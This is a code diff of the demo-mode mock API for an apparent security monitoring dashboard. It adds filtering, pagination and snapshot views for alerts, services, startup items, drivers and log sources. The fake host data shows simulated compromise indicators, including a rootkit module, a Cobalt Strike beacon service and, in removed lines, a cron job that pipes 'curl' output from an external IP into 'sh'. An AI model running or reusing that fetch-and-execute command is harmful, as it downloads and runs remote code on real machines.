@@ -3,6 +3,7 @@
 // No backend or database required; deploys to Netlify free tier.
 
 import RAW from './data.json';
+import { demoDashboardSnapshot } from './dashboard';
 
 const D = RAW as Record<string, any[]>;
 
@@ -18,6 +19,30 @@ function paginate(arr: any[], sp: URLSearchParams) {
 }
 
 function ok(data: unknown, status = 200) { return { data, status }; }
+const demoSoftwareReceipt = new Date().toISOString();
+
+function demoSoftwareSnapshot(
+  rows: Record<string, string | number | null>[], sp: URLSearchParams, kind: string, sourceNames: string[] = [],
+) {
+  const snapshot = `demo-${kind}`;
+  if (sp.get('snapshot') && sp.get('snapshot') !== snapshot) {
+    return ok({ code: `${kind}_snapshot_changed` }, 409);
+  }
+  const q = (sp.get('q') ?? '').trim().toLowerCase();
+  const matched = rows.filter(row => Object.values(row).some(value => String(value ?? '').toLowerCase().includes(q)));
+  const { data, page, per_page: limit } = paginate(matched, new URLSearchParams({
+    page: sp.get('page') ?? '1', per_page: sp.get('limit') ?? '50',
+  }));
+  return ok({
+    rows: data.map(row => ({ ...row, collected_at: demoSoftwareReceipt })),
+    snapshot, page, limit, total: rows.length, matched: matched.length,
+    received_at: demoSoftwareReceipt, status: 'current',
+    ...(sourceNames.length ? { sources: Object.fromEntries(sourceNames.map(source => [source, {
+      state: 'collected', checked_at: demoSoftwareReceipt, last_success_at: demoSoftwareReceipt,
+    }])) } : {}),
+  });
+}
+
 function notFound()  { return { data: { error: 'not found' }, status: 404 }; }
 function demoBlock() { return { data: { error: 'Action disabled in demo mode' }, status: 403 }; }
 
@@ -1577,6 +1602,10 @@ export function demoRoute(
   }
 
   // ── Dashboard ─────────────────────────────────────────────────────────────
+  if (p === '/dashboard/snapshot') {
+    const snapshot = demoDashboardSnapshot(sp);
+    return snapshot ? ok(snapshot) : ok({ error: 'invalid dashboard filters' }, 400);
+  }
   if (p === '/dashboard/overview') return ok(dashboardOverview());
   if (p === '/dashboard/metrics')  return ok(dashboardMetrics(sp.get('range') || '24h'));
 
@@ -1586,11 +1615,21 @@ export function demoRoute(
     let arr = [...D.alerts];
     const sev  = sp.get('severity');
     const aid  = sp.get('agent_id');
-    const stat = sp.get('status');
-    if (sev  && sev  !== 'all') arr = arr.filter((a: any) => a.severity === sev);
+    const stat = sp.get('status') || 'open';
+    const q = (sp.get('q') || '').trim().toLowerCase();
+    const from = sp.get('from');
+    const to = sp.get('to');
+    if (from && to && from > to) return ok({ error: 'to must be a UTC date on or after from' }, 400);
+    if (sev === 'other') arr = arr.filter(a => !['critical', 'high', 'medium', 'low'].includes(a.severity));
+    else if (sev && sev !== 'all') arr = arr.filter(a => a.severity === sev);
     if (aid)                    arr = arr.filter((a: any) => String(a.agent_id) === aid);
-    if (stat && stat !== 'all') arr = arr.filter((a: any) => a.status === stat);
-    const pg = paginate(arr, sp);
+    if (stat !== 'all') arr = arr.filter(a => a.status === stat);
+    if (q) arr = arr.filter(a => [a.rule_name, a.log_message, a.mitre_technique].some(value => String(value ?? '').toLowerCase().includes(q)));
+    if (from || to) arr = arr.filter(a => (!from || a.created_at.slice(0, 10) >= from) && (!to || a.created_at.slice(0, 10) <= to));
+    const pageParams = new URLSearchParams(sp);
+    const initial = paginate(arr, pageParams);
+    pageParams.set('page', String(Math.min(initial.page, Math.max(initial.pages, 1))));
+    const pg = paginate(arr.map(alert => ({ ...alert, hostname: D.agents.find(agent => agent.id === alert.agent_id)?.hostname })), pageParams);
     // alerts page reads result?.alerts; cloud/infra pages read r.data?.alerts
     return ok({ alerts: pg.data, page: pg.page, per_page: pg.per_page, total: pg.total, pages: pg.pages });
   }
@@ -1615,7 +1654,11 @@ export function demoRoute(
   if (p === '/incidents/paginated') {
     let arr = [...D.incidents];
     const st = sp.get('status');
+    const sev = sp.get('severity');
+    const q = (sp.get('q') || '').trim().toLowerCase();
     if (st && st !== 'all') arr = arr.filter((i: any) => i.status === st);
+    if (sev) arr = arr.filter(i => i.severity === sev);
+    if (q) arr = arr.filter(i => [i.title, i.description].some(value => String(value ?? '').toLowerCase().includes(q)));
     const pg = paginate(arr, sp);
     // page reads data.data — use "data" key
     return ok({ data: pg.data, page: pg.page, per_page: pg.per_page, total: pg.total, pages: pg.pages });
@@ -1680,15 +1723,32 @@ export function demoRoute(
       mitre_technique: a.mitre_tactic,
     })));
   }
+  if (/^\/cis\/agents\/\d+$/.test(p) && method === 'GET') {
+    const id = parseInt(p.split('/')[3], 10);
+    if (!D.agents.some(a => a.id === id)) return notFound();
+    return ok({ agent_id: id, platform: 'other', review_state: 'not_assessed', checked_at: null, score: null, coverage: null,
+      pass: 0, fail: 0, warn: 0, unknown: 0, total: 0, assessed: 0, inputs: [], findings: [] });
+  }
+  if (/^\/agents\/\d+\/security-status$/.test(p)) {
+    const id = parseInt(p.split('/')[2]);
+    const agent = D.agents.find(a => a.id === id);
+    if (!agent) return notFound();
+    return ok({ platform: 'other', sensor_health: 'current', last_seen: agent.last_seen,
+      posture_state: 'unavailable', checks: [], isolation_request: null });
+  }
   if (/^\/agents\/\d+\/vulnerabilities$/.test(p)) {
     const id = parseInt(p.split('/')[2]);
-    return ok(D.vulnerabilities.filter((v: any) => v.agent_id === id));
+    const findings = D.vulnerabilities.filter(v => v.agent_id === id);
+    if (sp.get('view') === 'assessment') {
+      return ok({ findings, last_attempt: null, last_complete: null, inventory_changed: false });
+    }
+    return ok(findings);
   }
   if (/^\/agents\/\d+\/risk$/.test(p))      return ok({ score: 72, factors: [] });
   if (/^\/agents\/\d+\/services$/.test(p)) {
     const id = parseInt(p.split('/')[2]);
     const isFirst = id === D.agents[0]?.id;
-    return ok([
+    const rows = [
       { service_name: 'sshd',         service_state: 'running', pid: 1234, start_type: 'automatic' },
       { service_name: 'nginx',         service_state: 'running', pid: 2345, start_type: 'automatic' },
       { service_name: 'xcloak-agent', service_state: 'running', pid: 3456, start_type: 'automatic' },
@@ -1698,7 +1758,17 @@ export function demoRoute(
         { service_name: 'cobalt-strike-beacon', service_state: 'running', pid: 9999, start_type: 'manual', suspicious: true },
       ] : []),
       { service_name: 'ufw',          service_state: 'running', pid: 789, start_type: 'automatic' },
-    ]);
+    ];
+    if (sp.get('view') !== 'snapshot') return ok(rows);
+    if (D.agents.some(agent => agent.id === id && agent.platform_category === 'windows')) {
+      return demoSoftwareSnapshot([
+        { service_name: 'EventLog', display_name: 'Windows Event Log', service_state: 'running', start_mode: 'auto' },
+        { service_name: 'Spooler', display_name: 'Print Spooler', service_state: 'stopped', start_mode: 'manual' },
+      ], sp, 'service');
+    }
+    return demoSoftwareSnapshot(rows.map(row => ({
+      service_name: row.service_name, service_state: row.service_state, start_mode: '', display_name: '',
+    })), sp, 'service');
   }
   if (/^\/agents\/\d+\/users$/.test(p)) {
     return ok([
@@ -1727,7 +1797,7 @@ export function demoRoute(
   if (/^\/agents\/\d+\/startup$/.test(p)) {
     const id = parseInt(p.split('/')[2]);
     const isFirst = id === D.agents[0]?.id;
-    return ok([
+    const rows = [
       { id: 1, name: 'xcloak-agent',       path: '/usr/bin/xcloak-agent-desktop', type: 'systemd', enabled: true,  state: 'active',     risk: 'none' },
       { id: 2, name: 'sshd',               path: '/usr/sbin/sshd',                type: 'systemd', enabled: true,  state: 'active',     risk: 'none' },
       { id: 3, name: 'nginx',              path: '/usr/sbin/nginx',                type: 'systemd', enabled: true,  state: 'active',     risk: 'none' },
@@ -1738,7 +1808,16 @@ export function demoRoute(
       ] : []),
       { id: 7, name: 'cron',              path: '/usr/sbin/cron',                  type: 'systemd', enabled: true,  state: 'active',     risk: 'none' },
       { id: 8, name: 'rsyslog',           path: '/usr/sbin/rsyslogd',              type: 'systemd', enabled: true,  state: 'active',     risk: 'none' },
-    ]);
+    ];
+    if (sp.get('view') !== 'snapshot') return ok(rows);
+    if (D.agents.some(agent => agent.id === id && agent.platform_category === 'windows')) {
+      return demoSoftwareSnapshot([
+        { name: 'Security notification', source: 'windows-logon', state: 'configured', location: 'Machine logon entries' },
+      ], sp, 'startup', ['windows-logon']);
+    }
+    return demoSoftwareSnapshot(rows.filter(row => row.type === 'systemd').map(row => ({
+      name: row.name + '.service', source: 'systemd', state: 'enabled', location: '',
+    })), sp, 'startup', ['systemd', 'xdg-system']);
   }
   if (/^\/agents\/\d+\/usb-history$/.test(p)) {
     const id = parseInt(p.split('/')[2]);
@@ -1755,7 +1834,7 @@ export function demoRoute(
     const id = parseInt(p.split('/')[2]);
     const isFirst = id === D.agents[0]?.id;
     return ok([
-      { id: 1, username: 'ubuntu',  tty: 'pts/0', ip: '10.0.2.55',      method: 'ssh', status: 'success', timestamp: new Date(Date.now() - 3600000).toISOString(),     duration_s: 3600 },
+      { id: 1, username: 'ubuntu',  tty: 'pts/0', ip: '10.0.2.55',      method: 'ssh', status: 'success', event_at: new Date(Date.now() - 3660000).toISOString(), timestamp: new Date(Date.now() - 3600000).toISOString(), duration_s: 3600 },
       ...(isFirst ? [
         { id: 2, username: 'root',  tty: 'pts/1', ip: '185.220.101.47', method: 'ssh', status: 'success', timestamp: new Date(Date.now() - 7200000).toISOString(),     duration_s: 1800, risk: 'critical' },
         { id: 3, username: 'root',  tty: 'pts/2', ip: '92.118.160.12',  method: 'ssh', status: 'failed',  timestamp: new Date(Date.now() - 7800000).toISOString(),     duration_s: 0,    risk: 'high' },
@@ -1766,29 +1845,54 @@ export function demoRoute(
       ]),
     ]);
   }
+  if (p.startsWith('/ste/') && method === 'GET') {
+    if (p === '/ste/options') return ok({ collectors: [], can_manage: false, can_generate_reports: false });
+    if (p === '/ste/dashboard') return ok({
+      total_tasks: 0, active_tasks: 0, paused_tasks: 0, failed_tasks: 0, running_tasks: 0,
+      total_executions: 0, completed_executions: 0, failed_executions: 0, avg_execution_time: 0,
+      pending_approvals: 0, unread_notifications: 0, upcoming_executions: [], recent_failures: [],
+    });
+    if (p === '/ste/analytics') return ok({
+      total_completed: 0, total_failed: 0, success_rate: 0, avg_duration_ms: 0,
+      completed_runtime_hours: 0, by_category: [], by_task_type: [],
+    });
+    if (['/ste/tasks', '/ste/executions', '/ste/upcoming', '/ste/approvals', '/ste/notifications', '/ste/audit'].includes(p)) return ok([]);
+  }
   if (/^\/agents\/\d+\/scheduled-tasks$/.test(p)) {
-    const id = parseInt(p.split('/')[2]);
-    const isFirst = id === D.agents[0]?.id;
-    return ok([
-      { id: 1, name: 'Daily Log Rotation',   command: '/usr/sbin/logrotate /etc/logrotate.conf', schedule: '0 0 * * *',   user: 'root',   type: 'cron', enabled: true,  risk: 'none' },
-      { id: 2, name: 'System Updates Check', command: '/usr/bin/apt-get update -q',              schedule: '0 6 * * 0',   user: 'root',   type: 'cron', enabled: true,  risk: 'none' },
-      { id: 3, name: 'Temp Cleanup',         command: '/usr/bin/find /tmp -mtime +7 -delete',    schedule: '0 3 * * *',   user: 'root',   type: 'cron', enabled: true,  risk: 'none' },
-      ...(isFirst ? [
-        { id: 4, name: 'sys_update',         command: '/tmp/.system/sys_update.sh > /dev/null',  schedule: '*/5 * * * *', user: 'root',   type: 'cron', enabled: true,  risk: 'critical' },
-        { id: 5, name: 'beacon_check',       command: 'curl -s http://185.220.101.47/cmd | sh',  schedule: '*/10 * * * *',user: 'nobody', type: 'cron', enabled: true,  risk: 'critical' },
-      ] : []),
-      { id: 6, name: 'XCloak Health Ping',   command: '/usr/bin/xcloak-agent-desktop --ping',   schedule: '* * * * *',   user: 'root',   type: 'cron', enabled: true,  risk: 'none' },
-    ]);
+    const id = Number(p.split('/')[2]);
+    const platform = D.agents.find(agent => agent.id === id)?.platform_category;
+    if (!platform) return notFound();
+    const windows = platform === 'windows';
+    const rows = windows ? [
+      { name: 'Maintenance', location: '\\Microsoft\\Windows\\Maintenance\\', state: 'ready', schedule: 'Daily', source: 'windows-scheduler', owner: '', line: 0 },
+    ] : platform === 'linux' ? [
+      { name: 'logrotate', location: '/etc/cron.d/logrotate', state: 'configured', schedule: '0 0 * * *', source: 'cron-drop-ins', owner: 'root', line: 1 },
+      { name: 'crontab', location: '/etc/crontab', state: 'configured', schedule: '17 * * * *', source: 'cron-system', owner: 'root', line: 6 },
+    ] : [];
+    return sp.get('view') === 'snapshot'
+      ? demoSoftwareSnapshot(rows, sp, 'scheduled_task', windows ? ['windows-scheduler'] : ['cron-system', 'cron-drop-ins', 'cron-spool'])
+      : ok(rows);
   }
   if (/^\/agents\/\d+\/drivers$/.test(p)) {
-    return ok([
+    const rows = [
       { id: 1, name: 'virtio_net',    description: 'VirtIO Network Driver',         version: '1.0.0',  status: 'loaded',   path: '/lib/modules/5.15/kernel/drivers/net/virtio_net.ko',    signed: true  },
       { id: 2, name: 'ext4',          description: 'Ext4 Filesystem Driver',        version: '1.0.0',  status: 'loaded',   path: '/lib/modules/5.15/kernel/fs/ext4/ext4.ko',               signed: true  },
       { id: 3, name: 'virtio_blk',    description: 'VirtIO Block Driver',           version: '1.0.0',  status: 'loaded',   path: '/lib/modules/5.15/kernel/drivers/block/virtio_blk.ko',   signed: true  },
       { id: 4, name: 'iptable_filter',description: 'iptables Filter Table',         version: '1.0.0',  status: 'loaded',   path: '/lib/modules/5.15/kernel/net/ipv4/netfilter/',            signed: true  },
       { id: 5, name: 'usbcore',       description: 'USB Core Driver',               version: '1.0.0',  status: 'loaded',   path: '/lib/modules/5.15/kernel/drivers/usb/core/usbcore.ko',   signed: true  },
       { id: 6, name: 'rootkit_mod',   description: 'Unknown LKM (unsigned)',         version: '0.0.1',  status: 'loaded',   path: '/tmp/.rootkit/rkit.ko',                                  signed: false, risk: 'critical' },
-    ]);
+    ];
+    if (sp.get('view') !== 'snapshot') return ok(rows);
+    const id = Number(p.split('/')[2]);
+    if (D.agents.some(agent => agent.id === id && agent.platform_category === 'windows')) {
+      return demoSoftwareSnapshot([
+        { name: 'disk', display_name: 'Disk Driver', state: 'running', start_mode: 'boot' },
+        { name: 'Tcpip', display_name: 'TCP/IP Protocol Driver', state: 'running', start_mode: 'boot' },
+      ], sp, 'driver');
+    }
+    return demoSoftwareSnapshot(rows.map(row => ({
+      name: row.name, display_name: '', state: 'live', size_bytes: null, used_by: '', start_mode: '',
+    })), sp, 'driver');
   }
   if (/^\/agents\/\d+\/policies$/.test(p)) {
     const id = parseInt(p.split('/')[2]);
@@ -1812,7 +1916,10 @@ export function demoRoute(
     const id = parseInt(p.split('/')[2]);
     return ok(D.fim_alerts.filter((f: any) => f.agent_id === id));
   }
-  if (/^\/agents\/\d+\/fim\/baseline$/.test(p)) return ok([]);
+  if (/^\/agents\/\d+\/fim\/baseline$/.test(p)) {
+    const id = parseInt(p.split('/')[2]);
+    return ok(sp.get('view') === 'scan' ? { files: [], scan: null, alerts: D.fim_alerts.filter(f => f.agent_id === id) } : []);
+  }
 
   // ── IOCs — indicator/enabled keys ─────────────────────────────────────────
   if (p === '/iocs') {
@@ -1840,6 +1947,9 @@ export function demoRoute(
   if (p === '/threat/scores') return ok([]);
   if (p === '/threat/fleet')  return ok(FLEET_SUMMARIES);  // array, not object
   if (p === '/ai/anomalies')  {
+    if (sp.get('view') === 'assessment') {
+      return ok({ provider: 'demo', provider_configured: false, last_attempt: null, last_complete: null, findings: [], history: [] });
+    }
     const aid = sp.get('agent_id');
     return ok(aid ? D.network_anomalies.filter((n: any) => String(n.agent_id) === aid).slice(0, 10) : []);
   }
@@ -1905,12 +2015,23 @@ export function demoRoute(
   }
 
   // ── Cases — list returns {cases,total}; detail returns {case,comments,evidence,alerts} ─
-  if (p === '/cases') {
+  if (p === '/cases' || p === '/cases/paginated') {
     const st  = sp.get('status');
+    const sev = sp.get('severity');
+    const q = (sp.get('q') || '').trim().toLowerCase();
     const ph  = sp.get('phase');
     let arr   = [...D.cases];
     if (st) arr = arr.filter((c: any) => c.status === st);
+    if (sev) arr = arr.filter(c => c.severity === sev);
+    if (q) arr = arr.filter(c => [c.title, c.description, c.assigned_to_name].some(value => String(value ?? '').toLowerCase().includes(q)));
     if (ph) arr = arr.filter((c: any) => c.phase === ph);
+    if (p === '/cases/paginated') {
+      const params = new URLSearchParams(sp);
+      params.set('per_page', sp.get('limit') || '25');
+      const initial = paginate(arr, params);
+      params.set('page', String(Math.min(initial.page, Math.max(initial.pages, 1))));
+      return ok(paginate(arr, params));
+    }
     const pg = paginate(arr, sp);
     return ok({ cases: pg.data, total: pg.total, page: pg.page, pages: pg.pages });
   }
@@ -2485,49 +2606,38 @@ export function demoRoute(
   }
 
   // ── Log Sources ───────────────────────────────────────────────────────────
-  if (!(globalThis as any).__demoLogSources) {
-    (globalThis as any).__demoLogSources = D.log_sources.map((s: any) => ({ ...s }));
-    (globalThis as any).__demoLsNextId   = 100;
-  }
-  const _demoLS: any[] = (globalThis as any).__demoLogSources;
-
-  if (p === '/log-sources' && method === 'GET') return ok(_demoLS);
-  if (p === '/log-sources' && method === 'POST') {
-    const b = JSON.parse(body || '{}');
-    const isHttp = b.source_type === 'http';
-    const newSrc = {
-      id:           (globalThis as any).__demoLsNextId++,
-      name:         b.name || 'New Source',
-      source_type:  b.source_type || 'syslog',
-      ip_address:   b.ip_address || null,
-      format:       b.format || 'auto',
-      device_type:  b.device_type || 'generic',
-      enabled:      true,
-      last_event:   null,
-      event_count:  0,
-      created_at:   new Date().toISOString(),
-      api_key:      isHttp ? `demo-key-${Math.random().toString(36).slice(2,18)}` : undefined,
-      api_key_hint: isHttp ? '…demo' : undefined,
+  if (p.startsWith('/log-sources')) {
+    const sources = D.log_sources;
+    const statusForSource = (source: typeof sources[number]) => {
+      if (!source.enabled) return 'disabled';
+      if (!source.last_event) return 'waiting';
+      const age = Date.now() - new Date(source.last_event).getTime();
+      return age < 300000 ? 'online' : age < 3600000 ? 'warning' : 'offline';
     };
-    _demoLS.push(newSrc);
-    return { status: 201, data: newSrc };
-  }
-  if (/^\/log-sources\/\d+$/.test(p) && method === 'PUT') {
-    const sid = parseInt(p.split('/')[2]);
-    const b   = JSON.parse(body || '{}');
-    const idx = _demoLS.findIndex((s: any) => s.id === sid);
-    if (idx !== -1) {
-      if (b.name        !== undefined) _demoLS[idx].name        = b.name;
-      if (b.device_type !== undefined) _demoLS[idx].device_type = b.device_type;
-      if (b.enabled     !== undefined) _demoLS[idx].enabled     = b.enabled;
+
+    if (p === '/log-sources') return ok(sources);
+    if (p === '/log-sources/receiver') return ok({
+      syslog_udp: { status: 'unavailable', port: 0 },
+      syslog_tcp: { status: 'unavailable', port: 0 },
+    });
+    if (p === '/log-sources/monitoring') {
+      const counts = { online: 0, warning: 0, offline: 0, waiting: 0, disabled: 0, unavailable: 0 };
+      const health = sources.map(source => {
+        const status = statusForSource(source);
+        counts[status]++;
+        return { id: source.id, name: source.name, status, last_event: source.last_event, eps: 0, events_last_minute: 0, daily_events: 0 };
+      });
+      return ok({ ...counts, total: sources.length, total_eps: 0, events_last_minute: 0, daily_events: 0, sources: health });
     }
-    return ok({ ok: true });
-  }
-  if (/^\/log-sources\/\d+$/.test(p) && method === 'DELETE') {
-    const sid = parseInt(p.split('/')[2]);
-    const idx  = _demoLS.findIndex((s: any) => s.id === sid);
-    if (idx !== -1) _demoLS.splice(idx, 1);
-    return ok({ ok: true });
+
+    const route = /^\/log-sources\/(\d+)\/(health|stats|parser|recent-logs)$/.exec(p);
+    if (route) {
+      const source = sources.find(item => item.id === Number(route[1]));
+      if (!source) return ok({ error: 'log source not found' }, 404);
+      if (route[2] === 'parser') return ok({ configured_format: source.format, mode: 'auto', formats: {}, sample_count: 0 });
+      if (route[2] === 'recent-logs') return ok({ logs: [] });
+      return ok({ status: statusForSource(source), eps: 0, daily_events: 0, events_last_minute: 0, last_event: source.last_event });
+    }
   }
 
   // ── Log Search / Live Logs ────────────────────────────────────────────────
